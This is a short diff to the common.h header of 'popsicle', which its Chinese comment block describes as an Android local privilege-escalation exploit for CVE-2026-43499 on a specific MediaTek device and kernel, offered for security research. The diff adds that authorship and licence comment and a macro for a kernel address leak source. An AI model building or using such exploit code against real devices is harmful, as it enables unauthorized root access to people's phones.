@@ -1,3 +1,11 @@
+/*
+ * 作者：酶游明 (Enzymeym)
+ * 酷安：Enzymeym
+ * 项目：popsicle - CVE-2026-43499 安卓本地提权漏洞利用
+ * 适配：T5M (dash) / MT6991 / Linux 6.6.118-android15
+ * 许可证：AGPL-3.0（GNU Affero General Public License v3），详见根目录 LICENSE
+ * 仅供安全研究与教育用途，禁止非法使用
+ */
 #ifndef COMMON_H
 #define COMMON_H
 
@@ -102,6 +110,8 @@ _Static_assert(SKB_RECLAIM_SIZE == 0x8e80,
 #define SLIDE_INIT_TASK P0_DATA_ALIAS_CONST(SLIDE_INIT_TASK_IMAGE)
 #define SLIDE_ROOT_TASK_GROUP \
   P0_DATA_ALIAS_CONST(SLIDE_ROOT_TASK_GROUP_IMAGE)
+#define SLIDE_BOOTID_LEAK_SOURCE \
+  P0_DATA_ALIAS_CONST(SLIDE_BOOTID_LEAK_SOURCE_IMAGE)
 
 #define PAGE_PAYLOAD_FOPS 0
 #define PAGE_PAYLOAD_SLIDE 1
